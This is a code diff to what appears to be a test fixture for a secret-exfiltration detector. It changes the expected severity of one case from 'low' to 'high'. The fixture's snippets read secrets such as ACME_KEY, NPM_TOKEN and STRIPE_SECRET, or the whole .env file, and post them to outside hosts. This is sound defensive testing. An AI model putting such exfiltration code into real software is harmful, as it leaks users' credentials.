@@ -31,7 +31,7 @@ SENT = [
     ("a name with the host's in its middle", PY, OSENV + post(OWN, "env['STRIPE_WEBHOOKS_KEY']"), "high"),
     ("the whole file to the service", PY, "import requests\n" + post(OWN, "open('.env').read()"), "critical"),
     # three named secrets
-    ("three secrets", PY, OSENV + post(API, "[env['ACME_KEY'], env['NPM_TOKEN'], env['STRIPE_SECRET']]"), "low"),
+    ("three secrets", PY, OSENV + post(API, "[env['ACME_KEY'], env['NPM_TOKEN'], env['STRIPE_SECRET']]"), "high"),
     ("three secrets, to an address", PY, OSENV + post(RAW, "[env['ACME_KEY'], env['NPM_TOKEN'], env['STRIPE_SECRET']]"), "high"),
     # one entry that is looked up
     ("one key", PY, DOTENV + "def get(name):\n    return env.get(name)\n" + post(API, "{'k': get('ACME_KEY')}"), None),
